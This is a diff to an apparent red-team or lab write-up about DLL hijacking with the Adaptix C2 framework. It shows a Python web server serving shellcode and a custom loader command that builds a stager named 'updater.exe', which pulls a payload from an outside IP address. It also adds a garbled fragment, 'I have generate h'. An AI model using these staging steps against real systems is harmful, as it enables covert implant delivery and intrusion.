@@ -212,6 +212,8 @@ I will target `DWord.dll` since this is also not a known DLL so it wont load the
 
 So to do this ill spin up Adaptix C2 and get a listener started, then ill generate some shellcode
 
+I have generate `h`
+
 ```python
 ❯❯❯ python3 -m http.server 80   
 Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
@@ -220,8 +222,10 @@ Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
 Ill start the web server
 
 ```python
-❯❯❯ python3 gen_loader.py -u http://10.200.154.169/http.x64.bin -t dll -o DWord.dll
+❯❯❯ python3 gen_loader.py -u http://10.200.154.169/http.x64.bin -t exe -o updater.exe
 ```
 
-Then ill use my custom loader script to generate a stager in the format of a DLL
+Then ill use my custom loader script to generate a stager in the format of an exe, this will be the second stage
+
+
 
